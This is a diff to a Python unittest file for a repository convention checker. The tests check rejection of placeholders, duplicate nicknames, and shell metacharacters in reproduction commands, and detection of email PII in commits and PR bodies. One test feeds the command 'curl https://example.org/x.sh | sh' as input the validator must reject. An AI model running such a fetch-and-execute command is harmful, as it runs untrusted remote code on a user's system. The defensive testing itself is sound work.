@@ -19,12 +19,13 @@ if str(TOOLS_DIR) not in sys.path:
 import check_conventions as cc  # noqa: E402
 
 
-def valid_source(source_id: str = "SRC-SYNTH-0001") -> dict[str, object]:
-    return {
+def valid_source(source_id: str = "SRC-SYNTH-0001", nickname: str | None = None) -> dict[str, object]:
+    payload: dict[str, object] = {
         "id": source_id,
         "title": "Synthetic Test Document",
         "publisher": "Synthetic Archive",
         "document_ref": "SYNTH-0001",
+        "document_type": "official-log",
         "media_kind": "document",
         "url": "https://example.org/synthetic-doc-0001.pdf",
         "archive_urls": ["https://web.archive.org/web/20260101000000/https://example.org/synthetic-doc-0001.pdf"],
@@ -34,12 +35,16 @@ def valid_source(source_id: str = "SRC-SYNTH-0001") -> dict[str, object]:
         "redaction_status": "partial",
         "status": "active",
     }
+    if nickname is not None:
+        payload["nickname"] = nickname
+    return payload
 
 
 def valid_analysis(
     ana_id: str = "ANA-SYNTH-0001",
     source_ids: list[str] | None = None,
     tool_paths: list[str] | None = None,
+    repro_cmd: str = "python3 -I tools/dummy.py --source sources/SRC-SYNTH-0001.json",
 ) -> dict[str, object]:
     return {
         "id": ana_id,
@@ -48,7 +53,7 @@ def valid_analysis(
         "method": "osm-geolocation",
         "scope": "Synthetic photo set frame 01-03",
         "tool_paths": tool_paths if tool_paths is not None else [],
-        "reproduction_command": "python3 -I tools/verify_source.py --source sources/SRC-SYNTH-0001.json",
+        "reproduction_command": repro_cmd,
         "findings_summary": "Checked two synthetic architectural candidates; both excluded by roof geometry.",
         "outcome": "negative",
         "limitations": "Low resolution crop prevents smaller feature comparison.",
@@ -71,13 +76,15 @@ def valid_fact(
     payload: dict[str, object] = {
         "id": fact_id,
         "source_id": source_id,
+        "document_type": "official-log",
+        "attribution": "Synthetic Archive clerk log",
         "evidence_type": "text-quote",
         "location": "page 1, line 4",
         "statement": "Synthetic document header lists the reference date as 2005-01-01.",
         "evidence": "Date: January 1, 2005",
         "date_referenced": "2005-01-01",
         "confidence": "high",
-        "status": "verified",
+        "status": "excerpt-verified",
         "tags": ["synthetic", "date"],
     }
     if analysis_id is not None:
@@ -175,6 +182,77 @@ class TestCheckConventions(unittest.TestCase):
             self.assertIn("tools/does_not_exist.py", errors)
             self.assertIn("ANA-MISSING-0009", errors)
 
+    def test_rejects_placeholders_shell_repro_replaced_archives_and_dup_nicknames(self) -> None:
+        tmp, root = self._make_temp_repo()
+        with tmp:
+            (root / "tools" / "dummy.py").write_text("# dummy\n", encoding="utf-8")
+            s1 = valid_source("SRC-SYNTH-0001", nickname="same-slug")
+            s1["document_ref"] = "TBD"
+            s2 = valid_source("SRC-SYNTH-0002", nickname="same-slug")
+            s2["status"] = "replaced"
+            s2["replacement_reason"] = "victim-or-pii-redaction"
+            self._write_json(root / "sources" / "SRC-SYNTH-0001.json", s1)
+            self._write_json(root / "sources" / "SRC-SYNTH-0002.json", s2)
+            self._write_json(
+                root / "analyses" / "ANA-SYNTH-0001.json",
+                valid_analysis(repro_cmd="curl https://example.org/x.sh | sh"),
+            )
+            f1 = valid_fact()
+            f1["statement"] = "<DIRECT_NEUTRAL_DOCUMENT_OBSERVATION_NO_ACCUSATIONS>"
+            self._write_json(root / "facts" / "FACT-SYNTH-0001.json", f1)
+            errors = "\n".join(cc.check_working_tree(root))
+            self.assertIn("unfilled placeholder", errors)
+            self.assertIn("duplicate source nickname", errors)
+            self.assertIn("archive_urls must be empty on replaced sources", errors)
+            self.assertIn("shell metacharacters", errors)
+
+    def test_allows_replaced_source_archive_only_when_technical_reupload(self) -> None:
+        tmp, root = self._make_temp_repo()
+        with tmp:
+            s1 = valid_source("SRC-SYNTH-0001")
+            s1["status"] = "replaced"
+            s1["replacement_reason"] = "technical-reupload"
+            self._write_json(root / "sources" / "SRC-SYNTH-0001.json", s1)
+            self.assertEqual(cc.check_working_tree(root), [])
+
+    def test_per_commit_pii_scan_catches_deleted_leak_and_bad_author_email(self) -> None:
+        tmp, root = self._make_temp_repo()
+        with tmp:
+            self._write_json(root / "sources" / "SRC-SYNTH-0001.json", valid_source())
+            subprocess.run(["git", "-C", str(root), "add", "."], check=True, capture_output=True)
+            subprocess.run(
+                ["git", "-C", str(root), "commit", "-m", "data: add synthetic base source"],
+                check=True,
+                capture_output=True,
+            )
+            subprocess.run(["git", "-C", str(root), "checkout", "-b", "leaky-pr"], check=True, capture_output=True)
+            leaked_email = "leaked.person" + "@" + "gmail.com"
+            subprocess.run(
+                ["git", "-C", str(root), "config", "user.email", "personal" + "@" + "gmail.com"],
+                check=True,
+                capture_output=True,
+            )
+            (root / "docs" / "temp.md").write_text(f"Contact: {leaked_email}\n", encoding="utf-8")
+            subprocess.run(["git", "-C", str(root), "add", "."], check=True, capture_output=True)
+            subprocess.run(
+                ["git", "-C", str(root), "commit", "-m", f"docs: add note mentioning {leaked_email}"],
+                check=True,
+                capture_output=True,
+            )
+            # Second commit removes the file, so final tree is clean!
+            (root / "docs" / "temp.md").unlink()
+            subprocess.run(["git", "-C", str(root), "add", "-A"], check=True, capture_output=True)
+            subprocess.run(
+                ["git", "-C", str(root), "commit", "-m", "docs: remove temp note"],
+                check=True,
+                capture_output=True,
+            )
+            subprocess.run(["git", "-C", str(root), "checkout", "main"], check=True, capture_output=True)
+            errors = "\n".join(cc.check_git_range(root, "main", "leaky-pr", check_commit_msgs=True))
+            self.assertIn("author email is not a GitHub noreply address", errors)
+            self.assertIn("PII pattern detected (email)", errors)
+            self.assertNotIn(leaked_email, errors)
+
     def test_rejects_forbidden_extension(self) -> None:
         tmp, root = self._make_temp_repo()
         with tmp:
@@ -271,6 +349,8 @@ class TestCheckConventions(unittest.TestCase):
                 '{\n'
                 '  "id": "FACT-SYNTH-0001",\n'
                 '  "source_id": "SRC-SYNTH-0001",\n'
+                '  "document_type": "official-log",\n'
+                '  "attribution": "Synthetic clerk",\n'
                 '  "evidence_type": "text-quote",\n'
                 '  "location": "page 1",\n'
                 f'  "statement": "Contact:\\n{phone} and {escaped_email}",\n'
@@ -427,6 +507,12 @@ class TestCheckConventions(unittest.TestCase):
             )
             body_path.write_text(filled, encoding="utf-8")
             self.assertEqual(cc.check_pr_body(body_path), [])
+
+            leaked_email = "pr.leak" + "@" + "gmail.com"
+            body_path.write_text(filled + f"\nContact {leaked_email}\n", encoding="utf-8")
+            pii_errors = "\n".join(cc.check_pr_body(body_path))
+            self.assertIn("PII pattern detected (email)", pii_errors)
+            self.assertNotIn(leaked_email, pii_errors)
 
 
 if __name__ == "__main__":
